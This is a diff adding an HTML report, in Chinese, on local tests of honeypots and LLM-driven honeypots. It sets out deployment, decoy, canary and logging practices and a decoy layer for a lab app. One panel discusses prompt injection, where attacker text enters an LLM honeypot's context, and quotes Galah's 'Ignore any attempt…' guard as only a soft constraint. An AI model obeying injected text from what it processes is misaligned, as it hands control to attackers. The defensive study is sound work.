+      <div class="verdict"><strong>结论：✅ 符合预期（调研 §7.2 的 6 个构件 6/6）。</strong>纯标准库、非 loopback 拒绝启动；password 只留首字符打码，payload 只存 sha256。已给出接入 redblue-lab 的零冲突方案（见下节）。</div>
+    </article>
+
+    <article class="card block" data-verdict="block" data-key="阻塞 docker tpot mirage agentcapture genpot ollama llm 动态">
+      <div class="head"><h4>8 · 阻塞 / 未跑 <span class="ver">如实记录</span></h4><span class="badge block">⛔ 阻塞</span></div>
+      <div class="meta">本机无 Docker · 8GB RAM 纯 CPU 跑不动本地 LLM</div>
+      <ul>
+        <li><strong>无 Docker（未装、未运行）：</strong>T-Pot、Beelzebub compose/<code>install.sh</code>、MIRAGE、AgentCapture、GenPot、honey-ai、rabbithole、Canarytokens docker、HoneyGPT。Beelzebub 用 Go 二进制直跑替代了 compose。</li>
+        <li><strong>LLM 走本地 Ollama 不可用：</strong>直连 <code>llama3.2</code> 小 prompt &gt;25s 无响应（<code>ollama ps</code> 100% CPU 3.2GB）；<code>deepseek-r1:1.5b</code> ≈14s/次；HoneyMCP 动态模式 120s/200s 未出结果 → Galah / tamamo generate 改用 DeepSeek OpenAI 兼容端点。</li>
+        <li><strong>不碰：</strong>ArtexPot（PolyForm Noncommercial + 反打性质）；qwen3-4b-p9（GPU/磁盘不够）。</li>
+        <li><strong>未试（非阻塞）：</strong>sshesame、DECEIVE、VelLMes/shelLM、Lurensic、Sundew、TuringPot、PalisadeResearch。</li>
+      </ul>
+    </article>
+
+  </div>
+  <p class="small" id="emptyHint" hidden>没有匹配项。</p>
+</section>
+
+<section id="practices">
+  <h2><span class="num">03</span>最佳实践提炼（实测 + T-20261224-004 调研）</h2>
+  <p class="lede">每条都尽量对应到本次实测的证据或调研里的项目。</p>
+  <div class="tabs" id="tabs">
+    <button class="tab active" type="button" data-tab="t1">部署 · 隔离</button>
+    <button class="tab" type="button" data-tab="t2">蜜签 · 诱饵设计</button>
+    <button class="tab" type="button" data-tab="t3">日志 · 告警</button>
+    <button class="tab" type="button" data-tab="t4">LLM 蜜罐注意</button>
+    <button class="tab" type="button" data-tab="t5">能与不能</button>
+  </div>
+  <div class="tabpanel" id="t1">
+    <h4>部署：隔离、只内网、别暴露公网、别与真凭据同网</h4>
+    <ul>
+      <li><strong>只绑 loopback / 隔离网段：</strong>本次 8 个端口全部 127.0.0.1（lsof 记录）。<strong>别照抄默认值</strong>：Cowrie 3.1.13 默认 <code>interface=0.0.0.0</code>；Galah 不传 <code>--interface</code> 绑 <code>:port</code>；OpenCanary <code>device.listen_addr</code> 默认全接口 → 都要显式改。</li>
+      <li><strong>不放生产网络、不和真实凭据/数据库同网：</strong>高交互（Cowrie proxy、真系统/QEMU 池）可能被当跳板；本次只跑 emulated shell。</li>
+      <li><strong>合成凭据：</strong>所有用户名/口令/flag 是教学合成值；假 <code>.env</code> 的 <code>AKIA…</code> 是随机串并标 <code>NOT-A-REAL-KEY</code>。</li>
+      <li><strong>面板/告警不暴露公网：</strong>HoneyMCP dashboard 默认 127.0.0.1:8001（本次关掉）；T-Pot 管理口 &gt;64000 且限来源；Beelzebub 官方要求授权隔离 lab host。</li>
+      <li><strong>关掉不需要的上报：</strong>T-Pot 默认向 Sicherheitstacho 回传（删 <code>ewsposter</code>）；本次告警只到本机 9099；Galah/tamamo 只调自己的 DeepSeek 端点。</li>
+      <li><strong>LLM 蜜罐设限额 + 限速 + 缓存：</strong>Galah 作者明确要求设 API 用量上限；实测新请求 2.5–3.1s 烧额度，缓存 0.002s。</li>
+      <li><strong>系统坑先排：</strong>macOS Intel 上 pin 死的新依赖会无 wheel（cryptography/bcrypt）；<code>proxy.golang.org</code> 直连超时 → <code>GOPROXY=https://goproxy.cn,direct</code>；HoneyMCP 要 <code>fastmcp==3.4.9</code>。</li>
+    </ul>
+  </div>
+  <div class="tabpanel" id="t2" hidden>
+    <h4>蜜签 / 诱饵设计</h4>
+    <ul>
+      <li><strong>唯一、可追溯、可轮换：</strong>32 hex 随机 token 持久化 <code>canary_token.txt</code>；每轮/每环境一个；不复用同一个 token 到处贴。</li>
+      <li><strong>放在「不该被碰」但会被扫到的地方：</strong><code>robots.txt</code> 的 <code>Disallow</code>、HTML 注释、<code>/decoy/backup.env</code>、<code>/decoy/private_keys.txt</code>、隐藏 <code>/canary/&lt;tok&gt;</code>、假上传接口；Galah 还会自动在 HTML 里埋 <code>/debug.php?source=1</code> 注释。</li>
+      <li><strong>假页面与真业务路由不冲突：</strong>独立前缀；接入已有应用先列真实路由——redblue-lab 的 NoteBox 有真实 <code>/admin</code>，诱饵就换 <code>/wp-admin</code> / <code>/console</code>。</li>
+      <li><strong>记录 ≠ 阻断：</strong>先全量记录用于观察/评级；HoneyMCP SCANNER 是少数「主动锁」例子（锁的是 MCP 会话不是网络）。</li>
+      <li><strong>不用真实凭据；</strong>假 token 一眼是假（<code>NOT-A-REAL-KEY</code> / <code>CANARY-…-DO-NOT-USE</code>），但对扫描器有吸引力。</li>
+      <li><strong>不做反打：</strong>ArtexPot 式「让 agent 执行代码」/ AgentCapture 式「招募 C2」高风险，不碰。</li>
+    </ul>
+  </div>
+  <div class="tabpanel" id="t3" hidden>
+    <h4>日志与告警</h4>
+    <ul>
+      <li><strong>统一结构化 JSONL：</strong>字段 <code>ts / src / event_type / severity / method / path / ua / payload_sha256 / username / password(脱敏) / ttp</code>。</li>
+      <li><strong>脱敏是硬要求：</strong>Cowrie、OpenCanary、tamamo 默认都记<strong>明文口令</strong>（实测 <code>"password":"admin"</code> / <code>logdata.PASSWORD</code> / webhook body <code>"password":"Payroll#2026"</code>）→ 加密/访问控制/最短留存；自写层只留 <code>password_masked</code>、payload 只存 sha256。</li>
+      <li><strong>验证「告警链路」本身：</strong>本地 9099 收到 OpenCanary 12 条、tamamo 7 条（带 HMAC secret）；生产接 IM/工单/SIEM。</li>
+      <li><strong>告警要有响应人：</strong>蜜签命中是 HIGH 置信度信号，要有值班/隔离/SLO；没有响应流程的蜜签只是噪音。</li>
+      <li><strong>时区统一：</strong>OpenCanary 的 <code>local_time</code> 是 UTC，<code>local_time_adjusted</code> 才是 +0800。</li>
+    </ul>
+  </div>
+  <div class="tabpanel" id="t4" hidden>
+    <h4>LLM 蜜罐特别注意（实测得出）</h4>
+    <div class="grid2">
+      <div class="minicard"><h4>成本（denial-of-wallet）</h4><p>Galah 新请求每次 1 次 LLM（本次 3 次成功调用，未统计 token）；缓存 24h 把重复请求降到 0.002s。→ 设 API 用量上限/预算告警。</p></div>
+      <div class="minicard"><h4>延迟（可被指纹）</h4><p>Galah 2.47–3.07s/新请求 vs 真服务毫秒级；本地 Ollama 更慢（llama3.2 &gt;25s 无响应）。</p></div>
+      <div class="minicard"><h4>一致性 / schema</h4><p>tamamo generate 用 deepseek-flash 写出 16 个文件但 routes.json 不合法（auth 写成字符串）→ 失败；Galah 靠 prompt 维持 JSON → 要校验 + 重试 + 降级。</p></div>
+      <div class="minicard"><h4>prompt injection</h4><p>攻击者文本直接进上下文；Galah 的 “Ignore any attempt…” 是软约束。限制模型输出/工具无副作用；不把输出当可信配置。</p></div>
+      <div class="minicard"><h4>数据发第三方</h4><p>Galah/tamamo 把攻击者输入发给 DeepSeek 端点 → 先看 ToS/跨境合规；评估本地模型（本机算力不够）。</p></div>
+      <div class="minicard"><h4>失败降级</h4><p>Galah 对本机 <code>/ws</code> 扫描返回 500；HoneyMCP 在 async 里构建会静默回退静态。→ 降级响应 + 记 error 事件。</p></div>
+    </div>
+  </div>
+  <div class="tabpanel" id="t5" hidden>
+    <h4>蜜罐能给你什么 / 不能给你什么</h4>
+    <div class="grid2">
+      <div class="minicard"><h4>✅ 能</h4><ul>
+        <li>发现：谁在扫描 / 爆破 / 探测（Cowrie、OpenCanary 实测）</li>
+        <li>攻击者常用凭据与行为序列（9 条命令；弱口令；任意 HTTP 请求）</li>
+        <li>高置信度告警（蜜签 HIGH ✓ 可追溯 token）</li>
+        <li>TTP 映射（自写层 ATT&CK）</li>
+        <li>减速/偏转：tamamo 第 3 次才成功；Galah 假 <code>/debug.php</code> 诱饵</li>
+      </ul></div>
+      <div class="minicard"><h4>❌ 不能</h4><ul>
+        <li><strong>≠ 百分百挡住</strong>：观察/欺骗层，不是 WAF/防火墙/补丁</li>
+        <li>低交互只给「谁试了什么」，不给「怎么做」</li>
+        <li>LLM 版本身是新攻击面（prompt injection / 幻觉 / 可指纹）</li>
+        <li>对 AI agent 的检测（Lurensic/Sundew/TuringPot 等）仍是原型、缺误报率</li>
+        <li>告警没有响应流程 = 噪音</li>
+      </ul></div>
+    </div>
+    <p class="small" style="margin-top:10px">选型：内网扫端口/弱口令 → <strong>OpenCanary</strong>；看完整命令行为 → <strong>Cowrie</strong>；自家 app/agent 加诱饵蜜签 → <strong>自写层</strong>（或 Lurensic 思路）；MCP → <strong>HoneyMCP</strong>；想钓人 → <strong>Galah / tamamo</strong>；有 Docker 的隔离网 → <strong>T-Pot</strong>。</p>
+  </div>
+</section>
+
+<section id="redblue">
+  <h2><span class="num">04</span>与 redblue-lab 结合</h2>
+  <p class="lede">现状：<code>redblue-lab/</code> 由 T-20261224-002 并行产出（NoteBox，仅 <code>127.0.0.1:8790</code>，Python 标准库，<code>app/notebox.py</code> 586 行；真实路由含 <code>/</code> <code>/login</code> <code>/notes</code> <code>/files</code> <code>/api/notes</code> <code>/api/admin/users</code> <strong><code>/admin</code></strong> <code>/reset</code>）。<strong>本任务未改 <code>redblue-lab/</code> 任何文件</strong>，只给设计与已验证的独立模块 <code>honeypot_layer/honeypot_layer.py</code>。</p>
+  <div class="grid2">
+    <div class="minicard">
+      <h4>零冲突接入点</h4>
+      <ul>
+        <li>拷贝 <code>honeypot_layer.py</code> → <code>redblue-lab/app/honeypot_layer.py</code>（纯标准库）</li>
+        <li><strong>避让真实路由：</strong>NoteBox 已有真实 <code>/admin</code> → 诱饵改用 <code>/wp-admin</code>、<code>/console/login</code>、<code>/canary/&lt;tok&gt;</code>、<code>/decoy/backup.env</code>、<code>/decoy/private_keys.txt</code>、<code>/api/v2/upload</code>（NoteBox 无 <code>/robots.txt</code> → 不冲突）</li>
+        <li>在 <code>Handler.do_GET</code> / <code>do_POST</code> 拿到 <code>p</code> 后、<code>_route_get/_route_post</code> 之前调 <code>layer.handle(...)</code>；<code>do_POST</code> 传 <code>self._body</code></li>
+        <li>业务首页 <code>page(...)</code> 的 <code>&lt;/body&gt;</code> 前 <code>layer.inject_canary(html)</code></li>
+        <li>每轮 <code>rounds/rN/</code> 独立 <code>honeypot_events.jsonl</code> + <code>canary.txt</code>（token 轮换）</li>
+      </ul>
+    </div>
+    <div class="minicard">
+      <h4>事件 schema（已实测）</h4>
+      <pre>{"seq":1,"ts":"2026-12-24T01:41:49+0800",
+ "event_type":"decoy_admin_login","severity":"MEDIUM",
+ "ttp":"T1078 - Valid Accounts / T1110 - Brute Force",
+ "method":"POST","path":"/admin","src":"127.0.0.1","ua":"Mozilla/5.0",
+ "payload_sha256":"a351cca8…","payload_len":34,
+ "username":"admin","password_masked":"S*************"}</pre>
+      <p><code>event_type ∈ {decoy_admin_login(MEDIUM), canary_hit(HIGH), decoy_file_read(HIGH), exploit_attempt(HIGH), decoy_probe(LOW)}</code>；<code>summarize()</code> 输出每 src 的 events/types/ttps/severity_max/<code>decoy_only</code>。</p>
+      <p><strong>评分结合：</strong><code>rating/rate.py</code> 可加「欺骗层信号」——<code>canary_hit</code> / <code>decoy_admin_login</code> / <code>exploit_attempt</code> 次数与 TTP 集合；<code>decoy_only</code> 用来区分「扫街型扫描器」与「会深入业务的红队 agent」。</p>
+    </div>
+  </div>
+  <div class="callout"><strong>为什么用自写层而不是把开源蜜罐塞进 redblue-lab：</strong>NoteBox 是标准库 <code>http.server</code>，没有中间件钩子；Cowrie/OpenCanary 是旁路进程（不同协议/端口）。「app 内蜜签」正是自写层的形状（调研 §7.2 的 6 个构件，已实测 6/6）。有 Docker 后：redblue-lab 侧继续用自写层，<strong>旁路</strong>加 OpenCanary + Cowrie，用同一套 <code>events.jsonl</code> 归一化。</div>
+</section>
+
+<section id="limits">
+  <h2><span class="num">05</span>阻塞、局限与合规声明</h2>
+  <div class="grid2">
+    <div class="minicard">
+      <h4>⛔ 阻塞与局限</h4>
+      <ul>
+        <li><strong>无 Docker：</strong>T-Pot / Beelzebub compose / MIRAGE / AgentCapture / GenPot / honey-ai / rabbithole / HoneyGPT / Canarytokens docker 未装未跑。</li>
+        <li><strong>LLM：</strong>本地 Ollama（8GB/CPU）不可用；Galah 与 tamamo generate 走 DeepSeek OpenAI 兼容端点（未统计 token）；未测 Anthropic/OpenAI 原生端点。</li>
+        <li><strong>tamamo：</strong>LLM generate 只试了 deepseek-flash + 1 次重试；tarpit/beacon/canary 诱饵未测。</li>
+        <li><strong>HoneyMCP：</strong>动态幽灵工具/COGNITIVE 动态/HTTP transport/webhook 未测。</li>
+        <li><strong>Beelzebub：</strong>只测 HTTP 静态 401；SSH-LLM / MCP / DB 例子未测。</li>
+        <li><strong>Galah：</strong>Suricata 规则、TLS 端口未测；<code>/ws</code> 500 是本地未知进程触发。</li>
+        <li><strong>Cowrie：</strong>只测 emulated shell；Telnet/proxy/QEMU/LLM 模式未测。</li>
+        <li><strong>OpenCanary：</strong>只启 HTTP + SSH；其他 handler 未测。</li>
+        <li><strong>自写层：</strong>尚未实际接入 redblue-lab 跑；token 轮换/加密未做。</li>
+      </ul>
+    </div>
+    <div class="minicard">
+      <h4>✅ 合规声明</h4>
+      <ul class="checklist" id="compliance">
+        <li>所有蜜罐/诱饵仅监听 <code>127.0.0.1</code>（8 端口 lsof 记录），收尾全部已停，无 0.0.0.0/公网</li>
+        <li>只对 127.0.0.1 发本地合成触发流量；无外部扫描/未授权测试</li>
+        <li>不打印/不落盘 env token；日志里的口令是合成触发值</li>
+        <li>venv / Go 仓库 / 二进制全在 <code>/tmp</code>，第三方源码不入库</li>
+        <li>未装 Docker；未改 <code>redblue-lab/</code>；未改系统全局配置</li>
+        <li>LLM 数据只到自有 DeepSeek 兼容端点；告警只到本机 127.0.0.1:9099</li>
+        <li>许可：Cowrie / OpenCanary BSD-3-Clause；HoneyMCP / tamamo / Galah Apache-2.0；Beelzebub GPL-3.0（仅本地运行未分发）</li>
+      </ul>
+    </div>
+  </div>
+</section>
+
+</main>
+<footer>
+  <div class="wrap">
+    T-20261224-005 · 蜜罐 / 智能蜜罐本地实测 · 2026-12-24 · 续 T-20261224-004 调研 · 关联 redblue-lab (T-20261224-002) 与 attack-agents-demo (T-20261224-001) · 完整报告：<a href="README.md">README.md</a> · 日志：<a href="logs/">logs/</a> · 自写层：<a href="honeypot_layer/honeypot_layer.py">honeypot_layer.py</a>
+  </div>
+</footer>
+
+<script>
+(function(){
+  try{ localStorage.removeItem("hp-demo-theme"); }catch(e){}
+  var root=document.documentElement;
+  var btn=document.getElementById("themeBtn");
+  if(btn){ btn.addEventListener("click",function(){ root.dataset.theme = root.dataset.theme==="dark" ? "light" : "dark"; }); }
+
+  var chips=Array.prototype.slice.call(document.querySelectorAll("#chips .chip"));
+  var cards=Array.prototype.slice.call(document.querySelectorAll("#cardGrid .card"));
+  var q=document.getElementById("q");
+  var shown=document.getElementById("shownCount");
+  var empty=document.getElementById("emptyHint");
+  var curFilter="all";
+  function apply(){
+    var term=(q&&q.value||"").trim().toLowerCase();
+    var n=0;
+    cards.forEach(function(c){
+      var okF = curFilter==="all" || c.dataset.verdict===curFilter;
+      var okQ = !term || (c.dataset.key+" "+c.textContent).toLowerCase().indexOf(term)>=0;
+      var show = okF && okQ;
+      c.classList.toggle("hidden", !show);
+      if(show) n++;
+    });
+    if(shown) shown.textContent="显示 "+n+" / "+cards.length;
+    if(empty) empty.hidden = n!==0;
+  }
+  chips.forEach(function(ch){
+    ch.addEventListener("click",function(){
+      chips.forEach(function(x){x.classList.remove("active");});
+      ch.classList.add("active");
+      curFilter=ch.dataset.f;
+      apply();
+    });
+  });
+  if(q) q.addEventListener("input",apply);
+  apply();
+
+  var tabs=Array.prototype.slice.call(document.querySelectorAll("#tabs .tab"));
+  tabs.forEach(function(t){
+    t.addEventListener("click",function(){
+      tabs.forEach(function(x){x.classList.remove("active");});
+      t.classList.add("active");
+      document.querySelectorAll(".tabpanel").forEach(function(p){ p.hidden = (p.id!==t.dataset.tab); });
+    });
+  });
+})();
+</script>
+</body>
+</html>
